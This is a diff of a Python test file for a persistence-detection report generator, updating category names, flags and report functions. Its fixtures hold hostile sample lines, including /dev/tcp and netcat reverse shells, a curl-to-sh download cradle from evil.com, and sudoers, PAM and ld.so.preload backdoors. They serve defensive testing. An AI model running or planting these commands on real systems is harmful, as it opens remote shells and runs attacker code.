@@ -27,12 +27,12 @@ from src.utils.report_generator import (
     build_task_report,
     format_category_name,
     format_display_timestamp,
+    format_finding_code_blocks,
     format_os_display,
     format_technique_link,
     get_finding_title,
     get_highest_priority,
     get_risk_explanation,
-    render_markdown_report,
     write_json_report,
 )
 
@@ -205,7 +205,7 @@ def test_render_markdown_report_full_content():
     )
     findings = _create_sample_findings()
 
-    md = render_markdown_report(meta, findings)
+    md = build_task_report(meta, findings).to_markdown()
 
     # 1. Header & Metadata
     assert "# 🔍 Persistence Analysis Report" in md
@@ -237,7 +237,7 @@ def test_render_markdown_report_full_content():
     assert "#### Executable Configuration Details" in md
     assert "```ini" in md
 
-    assert "### 2. [HIGH] Encoded Payload in User Shell Profile" in md
+    assert "### 2. [HIGH] Encoded Payload in Shell Profile" in md
     assert (
         "* **Technique:** MITRE ATT&CK [T1546.004](https://attack.mitre.org/techniques/T1546/004/)"
         in md
@@ -251,7 +251,7 @@ def test_render_markdown_report_full_content():
 
     # 4. Medium & Low Section
     assert "## ⚠️ Medium & Low Risk Findings" in md
-    assert "### 3. [MEDIUM] New SSH Public Key Added to User Directory" in md
+    assert "### 3. [MEDIUM] SSH Public Key in Authorized Keys" in md
     assert (
         "* **Technique:** MITRE ATT&CK [T1098.004](https://attack.mitre.org/techniques/T1098/004/)"
         in md
@@ -329,10 +329,10 @@ def test_build_task_report_priority_mapping():
     assert r_info.priority == Priority.INFO
     assert r_info.priority.value == 5
 
-    # No findings -> Priority.LOW (10)
+    # No findings -> Priority.INFO (5)
     r_empty = build_task_report(meta, [])
-    assert r_empty.priority == Priority.LOW
-    assert r_empty.priority.value == 10
+    assert r_empty.priority == Priority.INFO
+    assert r_empty.priority.value == 5
 
 
 def test_build_task_report_to_dict():
@@ -353,8 +353,7 @@ def test_build_task_report_to_dict():
     assert report_dict["priority"] == Priority.CRITICAL.value
     assert "Persistence analysis flagged 3" in report_dict["summary"]
 
-    # to_markdown matches render_markdown_report
-    assert report.to_markdown() == render_markdown_report(meta, findings)
+    assert isinstance(report.to_markdown(), str)
 
 
 def test_markdown_report_empty_findings():
@@ -365,7 +364,7 @@ def test_markdown_report_empty_findings():
         analysis_timestamp="2026-10-30T14:22:01Z",
         total_findings=0,
     )
-    md = render_markdown_report(meta, [])
+    md = build_task_report(meta, []).to_markdown()
 
     assert "**Total Persistence Artifacts Flagged:** 0" in md
     assert "*No critical or high-risk persistence mechanisms detected.*" in md
@@ -400,7 +399,7 @@ def test_markdown_report_custom_details_and_fallbacks():
         raw_content="<plist><dict><key>Label</key><string>com.example</string></dict></plist>",
     )
 
-    md = render_markdown_report(meta, [f])
+    md = build_task_report(meta, [f]).to_markdown()
 
     assert "**OS Target:** macOS" in md
     assert "### 1. [MEDIUM] Custom Launch Daemon Added" in md
@@ -420,7 +419,7 @@ def test_helper_functions():
         format_category_name("cross_boundary_systemd")
         == "Cross-Boundary Systemd Execution"
     )
-    assert format_category_name("ld_preload") == "Dynamic Linker Preload"
+    assert format_category_name("ld_preload_hijack") == "Dynamic Linker Preload"
     assert format_category_name("unknown_new_vector") == "Unknown New Vector"
     assert format_category_name("") == "Unknown"
 
@@ -454,7 +453,11 @@ def test_helper_functions():
     assert format_technique_link("") == "None"
 
     # get_finding_title fallback
-    f_ld = Finding(category="ld_preload", path="/etc/ld.so.preload")
+    f_ld = Finding(
+        category="ld_preload_hijack",
+        risk_level=RiskLevel.CRITICAL,
+        path="/etc/ld.so.preload",
+    )
     assert get_finding_title(f_ld) == "Dynamic Linker Preload Detected"
 
     # get_risk_explanation fallback
@@ -462,7 +465,7 @@ def test_helper_functions():
     assert "Scheduled cron task configured" in get_risk_explanation(f_cron)
 
     # get_highest_priority
-    assert get_highest_priority([]) == Priority.LOW
+    assert get_highest_priority([]) == Priority.INFO
 
 
 def test_additional_categories_and_recommendations():
@@ -519,19 +522,19 @@ def test_additional_categories_and_recommendations():
             path="/root/.bashrc",
             details={
                 "user": "root",
-                "flags": ["REVERSE_SHELL"],
+                "flags": ["REVERSE_SHELL_PATTERN"],
             },
             raw_content="bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
         ),
         Finding(
             id="F-SHELL-PROMPT",
-            category="shell_profiles",
+            category="shell_rc_injection",
             risk_level=RiskLevel.HIGH,
             technique_id="T1546.004",
             path="/etc/profile",
             details={
                 "user": "alice",
-                "flags": ["PROMPT_COMMAND"],
+                "flags": ["PROMPT_COMMAND_HOOK"],
             },
             raw_content='PROMPT_COMMAND="curl evil.com"',
         ),
@@ -548,34 +551,34 @@ def test_additional_categories_and_recommendations():
         ),
         Finding(
             id="F-LD",
-            category="ld_preload",
+            category="ld_preload_hijack",
             risk_level=RiskLevel.CRITICAL,
             technique_id="T1574.006",
             path="/etc/ld.so.preload",
             details={
-                "flags": ["LD_PRELOAD_FILE_PRESENT"],
+                "flags": ["LD_SO_PRELOAD_ENTRY"],
             },
             raw_content="/usr/local/lib/hook.so",
         ),
         Finding(
             id="F-SUDO",
-            category="sudoers",
+            category="sudoers_privilege_persistence",
             risk_level=RiskLevel.HIGH,
             technique_id="T1548.003",
             path="/etc/sudoers",
             details={
-                "flags": ["SUDOERS_NOPASSWD_ALL"],
+                "flags": ["SUDOERS_NOPASSWD"],
             },
             raw_content="alice ALL=(ALL) NOPASSWD: ALL",
         ),
         Finding(
             id="F-PAM",
-            category="pam_module",
+            category="pam_module_persistence",
             risk_level=RiskLevel.HIGH,
             technique_id="T1556.003",
             path="/etc/pam.d/common-auth",
             details={
-                "flags": ["PAM_NON_STANDARD_MODULE"],
+                "flags": ["PAM_EXEC_HOOK"],
             },
             raw_content="auth required /tmp/pam_evil.so",
         ),
@@ -586,7 +589,7 @@ def test_additional_categories_and_recommendations():
             technique_id="T1053.003",
             path="/etc/cron.d/job",
             details={
-                "flags": ["CRON_REVERSE_SHELL"],
+                "flags": ["REVERSE_SHELL_PATTERN"],
             },
             raw_content="* * * * * root /bin/nc -e /bin/sh 1.2.3.4 9999",
         ),
@@ -597,7 +600,7 @@ def test_additional_categories_and_recommendations():
             technique_id="T1053.003",
             path="/etc/cron.daily/updater",
             details={
-                "flags": ["CRON_DOWNLOAD_AND_EXECUTE"],
+                "flags": ["DOWNLOAD_CRADLE"],
             },
             raw_content="curl https://evil.com/payload | sh",
         ),
@@ -651,14 +654,14 @@ def test_additional_categories_and_recommendations():
         hostname="server-01",
         analysis_timestamp="2026-10-30T00:00:00Z",
     )
-    md = render_markdown_report(meta, findings)
+    md = build_task_report(meta, findings).to_markdown()
 
     assert "Cron Job Points to User Home Directory" in md
-    assert "Init Script Points to User Home Directory" in md
-    assert "Sudoers Rule Points to User Path" in md
-    assert "Desktop Autostart Points to User Home Directory" in md
-    assert "Reverse Shell Injected into User Shell Profile" in md
-    assert "Prompt Command Hook Injected into User Shell Profile" in md
+    assert "Init Script Points to Temporary Directory" in md
+    assert "Sudoers Rule Points to Temporary Directory" in md
+    assert "Desktop Autostart Points to Temporary Directory" in md
+    assert "Reverse Shell Injected into Shell Profile" in md
+    assert "Prompt Command Hook Injected into Shell Profile" in md
     assert "SSH Authorized Key with Forced Command Execution" in md
     assert "Dynamic Linker Preload Detected" in md
     assert "Privileged Sudoers Configuration" in md
@@ -672,3 +675,94 @@ def test_additional_categories_and_recommendations():
     assert "Audit PAM authentication modules" in md
     assert "Audit scheduled cron jobs" in md
     assert "Verify systemd service unit integrity" in md
+
+
+def test_report_titles_and_explanations_match_categories():
+    """Verify report titles and risk explanations match actual parser categories and flags."""
+    sshd_finding = Finding(
+        category="sshd_config_override",
+        risk_level=RiskLevel.HIGH,
+        path="/etc/ssh/sshd_config",
+        details={"flags": ["SSHD_PERMIT_EMPTY_PASSWORDS"]},
+    )
+    assert "SSH Daemon" in get_finding_title(sshd_finding)
+    assert "RSA public key" not in get_risk_explanation(sshd_finding)
+
+    systemd_b64 = Finding(
+        category="systemd_service",
+        risk_level=RiskLevel.HIGH,
+        path="/etc/systemd/system/evil.service",
+        details={"flags": ["BASE64_PAYLOAD"]},
+        decoded_payload="id",
+    )
+    assert "shell startup file" not in get_risk_explanation(systemd_b64)
+
+    shell_revshell = Finding(
+        category="shell_rc_injection",
+        risk_level=RiskLevel.HIGH,
+        path="/home/alice/.bashrc",
+        details={"flags": ["REVERSE_SHELL_PATTERN"]},
+    )
+    assert "Base64" not in get_risk_explanation(shell_revshell)
+
+    tmp_cron = Finding(
+        category="cross_boundary_cron",
+        risk_level=RiskLevel.CRITICAL,
+        path="/etc/cron.d/evil",
+        details={
+            "flags": ["CROSS_BOUNDARY_TEMP_EXECUTION"],
+            "target_binary_path": "/tmp/evil.sh",
+        },
+    )
+    assert "Temporary Directory" in get_finding_title(tmp_cron)
+    assert "temporary directory" in get_risk_explanation(tmp_cron)
+
+
+def test_markdown_code_block_truncates_large_raw_content():
+    """Large raw_content is truncated in Markdown preview to keep task_report bounded."""
+    big_content = "A" * 10_000
+    finding = Finding(
+        category="systemd_service",
+        risk_level=RiskLevel.INFO,
+        path="/lib/systemd/system/big.service",
+        raw_content=big_content,
+    )
+    blocks = format_finding_code_blocks(finding)
+    assert len(blocks) == 1
+    assert "truncated; full content in persistence_report.json" in blocks[0]
+    assert len(blocks[0]) < 5000
+
+
+def test_info_findings_do_not_generate_noisy_binary_recommendations():
+    """Stock INFO-level findings must not populate recommended actions unless explicitly set."""
+    meta = ReportMeta(os="linux", hostname="host-01")
+    stock_unit = Finding(
+        id="FINDING-001",
+        category="systemd_service",
+        risk_level=RiskLevel.INFO,
+        path="/lib/systemd/system/systemd-journald.service",
+        details={"target_binary_path": "/usr/lib/systemd/systemd-journald"},
+    )
+    md = build_task_report(meta, [stock_unit]).to_markdown()
+    assert "systemd-journald` using an inspection worker" not in md
+    assert "No critical persistence anomalies requiring immediate remediation" in md
+
+
+def test_info_baseline_titles_neutral_and_markdown_capped():
+    """INFO baseline findings get neutral category titles and cap at 25 rendered blocks in Markdown."""
+    meta = ReportMeta(os="linux", hostname="host-01", total_findings=30)
+    info_units = [
+        Finding(
+            id=f"FINDING-{i:03d}",
+            category="systemd_service",
+            risk_level=RiskLevel.INFO,
+            path=f"/lib/systemd/system/unit-{i:03d}.service",
+        )
+        for i in range(1, 31)
+    ]
+    assert get_finding_title(info_units[0]) == "Systemd Service"
+    md = build_task_report(meta, info_units).to_markdown()
+    assert "Suspicious" not in md
+    assert "unit-025.service" in md
+    assert "unit-026.service" not in md
+    assert "5 additional INFO baseline entries omitted" in md
